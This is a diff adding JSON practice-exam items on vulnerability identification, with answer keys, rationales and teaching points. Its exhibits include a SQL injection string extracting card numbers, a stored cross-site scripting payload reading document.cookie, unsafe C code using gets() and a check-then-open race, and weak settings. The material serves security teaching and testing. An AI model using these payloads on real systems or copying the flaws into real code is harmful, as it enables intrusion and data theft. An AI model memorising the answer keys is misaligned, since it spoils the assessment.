+          "text": "Increasing monitoring of gateway logs for unusual behaviour",
+          "correct": false,
+          "rationale": "Behaviour-based detection can spot exploitation or follow-on activity even without a signature.",
+          "misconception": "Underestimates detection when prevention is not possible."
+        }
+      ],
+      "explanation": "A zero-day is a vulnerability with no patch available (or unknown to the vendor). Signature-based tools rely on recognising known patterns, so they are the weakest defence against a new exploit. Effective responses are layered: apply vendor workarounds, reduce exposure, enforce MFA and least privilege, segment, monitor for anomalous behaviour, and patch as soon as a fix is released.",
+      "teaching_point": "Zero-days are defended with layered and behaviour-based controls, not with signatures or patches that do not yet exist.",
+      "reinforcement_example": "When a widely used file transfer product is found to have an actively exploited zero-day, a bank takes its internet-facing instance offline until the patch arrives: attack surface reduction.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-pbq01",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application",
+        "2.3.os-web",
+        "2.3.crypto-misconfig",
+        "2.3.mobile",
+        "2.3.zero-day"
+      ],
+      "type": "pbq_match",
+      "style": "pbq",
+      "difficulty": 2,
+      "concept": "vulnerability-identification",
+      "stem": "You are reviewing evidence from several systems. Match each exhibit to the vulnerability type it BEST shows. Each type may be used once or not at all.",
+      "categories": [
+        "Buffer overflow",
+        "Memory injection",
+        "Race condition",
+        "SQL injection",
+        "Cross-site scripting",
+        "Cryptographic",
+        "Misconfiguration",
+        "Side loading",
+        "Zero-day"
+      ],
+      "pairs": [
+        {
+          "item": "C code: char buf[32]; gets(buf);",
+          "answer": "Buffer overflow",
+          "rationale": "gets() reads input of unlimited length into a 32-byte buffer."
+        },
+        {
+          "item": "Web log: GET /orders?id=7 UNION SELECT card_number FROM payments--",
+          "answer": "SQL injection",
+          "rationale": "Input is altering a database query."
+        },
+        {
+          "item": "A profile 'display name' saved as <img src=x onerror=alert(document.cookie)> and shown to every visitor",
+          "answer": "Cross-site scripting",
+          "rationale": "Script stored by the site runs in other users' browsers."
+        },
+        {
+          "item": "Application config: password_hash = md5(password)  # no salt",
+          "answer": "Cryptographic",
+          "rationale": "A fast, broken hash with no salt is a weak cryptographic choice."
+        },
+        {
+          "item": "Cloud security group: allow TCP 3306 (MySQL) from 0.0.0.0/0",
+          "answer": "Misconfiguration",
+          "rationale": "An overly permissive rule exposes the database to the internet."
+        },
+        {
+          "item": "Setuid program: if (access(file, W_OK) == 0) { sleep(1); fd = open(file, O_WRONLY); }",
+          "answer": "Race condition",
+          "rationale": "The file is checked, then opened later; it can be swapped in the gap (TOC/TOU)."
+        },
+        {
+          "item": "MDM report: 'Install unknown apps' enabled for the browser; app installed from a third-party APK site",
+          "answer": "Side loading",
+          "rationale": "An app was installed from outside the official store."
+        },
+        {
+          "item": "Vendor advisory: flaw in the mail server is being actively exploited; no patch is yet available",
+          "answer": "Zero-day",
+          "rationale": "An exploited flaw with no available patch is a zero-day."
+        }
+      ],
+      "explanation": "Read each exhibit for its tell-tale sign. Unbounded input into a fixed buffer is a buffer overflow. `UNION SELECT` in a parameter is SQL injection. Script in stored content shown to others is XSS. Unsalted MD5 is a cryptographic weakness. A rule open to 0.0.0.0/0 is a misconfiguration. A check followed later by use of the same file is a TOC/TOU race condition. An APK from a third-party site is side loading. An exploited flaw with no patch is a zero-day. Memory injection is not shown in any exhibit.",
+      "teaching_point": "Identify a vulnerability from its signature in code, logs or configuration: what the input does, where it runs, and what setting or algorithm is weak.",
+      "reinforcement_example": "A firewall export showing 'permit ip any any' on an internet-facing interface is misconfiguration, while a VPN offering only SSL 3.0 is a cryptographic vulnerability.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-pbq02",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.virtualisation-cloud",
+        "2.3.hardware",
+        "2.3.supply-chain",
+        "2.3.os-web",
+        "2.3.zero-day"
+      ],
+      "type": "pbq_match",
+      "style": "pbq",
+      "difficulty": 3,
+      "concept": "vulnerability-classification",
+      "stem": "A risk register lists the issues below. Classify each one by the vulnerability type it BEST represents. Each type may be used once or not at all.",
+      "categories": [
+        "VM escape",
+        "Resource reuse",
+        "Firmware",
+        "End-of-life",
+        "Legacy",
+        "Service provider",
+        "Hardware provider",
+        "Software provider",
+        "OS-based",
+        "Zero-day"
+      ],
+      "pairs": [
+        {
+          "item": "An exploit in a virtual GPU driver lets code in a guest VM run on the physical host.",
+          "answer": "VM escape",
+          "rationale": "The guest broke isolation to reach the host."
+        },
+        {
+          "item": "A newly allocated cloud VM's memory contains fragments of another tenant's session data.",
+          "answer": "Resource reuse",
+          "rationale": "Resources were reassigned without being cleared."
+        },
+        {
+          "item": "A rootkit is found in laptop UEFI and survives reinstallation of the operating system.",
+          "answer": "Firmware",
+          "rationale": "UEFI is firmware that runs beneath the OS."
+        },
+        {
+          "item": "The manufacturer has announced it will release no further security updates for the storage array model in use.",
+          "answer": "End-of-life",
+          "rationale": "No more vendor updates is the defining feature of end-of-life."
+        },
+        {
+          "item": "A 1990s mainframe batch system, still maintained under a specialist support contract, only supports an unencrypted terminal protocol.",
+          "answer": "Legacy",
+          "rationale": "It is old technology the business depends on, but it is still supported, so it is legacy rather than end-of-life."
+        },
+        {
+          "item": "An outsourced managed backup company is breached, exposing copies of client data it holds.",
+          "answer": "Service provider",
+          "rationale": "The weakness lies with a third party providing a service."
+        },
+        {
+          "item": "Network cards bought from an unauthorised reseller contain counterfeit chips with altered firmware.",
+          "answer": "Hardware provider",
+          "rationale": "The physical equipment source introduced the weakness."
+        },
+        {
+          "item": "A flaw is found in an open-source logging library embedded in a vendor's HR application.",
+          "answer": "Software provider",
+          "rationale": "The weakness comes from software components supplied to you."
+        },
+        {
+          "item": "A kernel flaw lets any standard user on a server gain full administrator rights.",
+          "answer": "OS-based",
+          "rationale": "A flaw in the operating system kernel allows privilege escalation."
+        },
+        {
+          "item": "A browser flaw unknown to its vendor is exploited by a malicious web page; no fix exists yet.",
+          "answer": "Zero-day",
+          "rationale": "Unknown to the vendor and unpatched."
+        }
+      ],
+      "explanation": "The close pairs are deliberate. VM escape breaks out to the host; resource reuse leaks leftover data. End-of-life means no more vendor updates; legacy means old but relied upon, and the mainframe is still supported, so it is legacy. Supply chain items are classified by what the provider supplies: a service (managed backup), hardware (network cards) or software (an embedded library). A kernel privilege escalation is OS-based, and an unknown, unpatched browser flaw is a zero-day.",
+      "teaching_point": "Classify vulnerabilities by where the weakness lies: virtual isolation, reallocated resources, firmware, lifecycle status, provider type, the OS, or the absence of any patch.",
+      "reinforcement_example": "A hospital finds that its outsourced cloud email provider suffered a breach (service provider), while its own unsupported imaging workstation (end-of-life) sits on an isolated VLAN.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    }
+  ]
+}
